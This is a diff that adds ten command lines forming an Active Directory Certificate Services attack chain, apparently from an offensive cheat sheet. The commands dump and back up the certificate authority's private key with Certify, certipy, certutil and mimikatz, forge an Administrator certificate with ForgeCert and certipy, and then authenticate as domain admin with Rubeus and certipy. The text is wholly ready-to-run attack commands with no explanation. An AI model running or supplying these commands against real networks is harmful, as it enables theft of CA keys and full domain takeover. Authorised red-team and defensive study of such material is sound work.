@@ -1,0 +1,10 @@
+Certify.exe manage-self --dump-certs
+certipy ca -u 'administrator@corp.local' -p 'Passw0rd!' -ns '10.10.10.10' -target 'CA.CORP.LOCAL' -config 'CA.CORP.LOCAL\CORP-CA' -backup
+certutil -backupKey -f -p SuperSecurePassw0rd! C:\Windows\Tasks\CaBackupFolder
+mimikatz.exe "crypto::capi" "crypto::cng" "crypto::certificates /export"
+Certify.exe forge --ca-cert <pfx-path/base64-pfx> --upn Administrator --sid S-1-5-21-976219687-1556195986-4104514715-500
+ForgeCert.exe --CaCertPath "ca.pfx" --CaCertPassword "Password" --Subject "CN=User" --SubjectAltName "administrator@domain.local" --NewCertPath "administrator.pfx" --NewCertPassword "Password"
+certipy forge -ca-pfx 'CORP-CA.pfx' -upn 'administrator@corp.local' -sid 'S-1-5-21-...-500' -crl 'ldap:///'
+certipy forge -template 'attacker.pfx' -ca-pfx 'CORP-CA.pfx' -upn 'administrator@corp.local' -sid 'S-1-5-21-...-500'
+Rubeus.exe asktgt /user:Administrator /domain:dumpster.fire /certificate:<pfx-path/base64-pfx>
+certipy auth -pfx 'administrator_forged.pfx' -dc-ip '10.10.10.10'
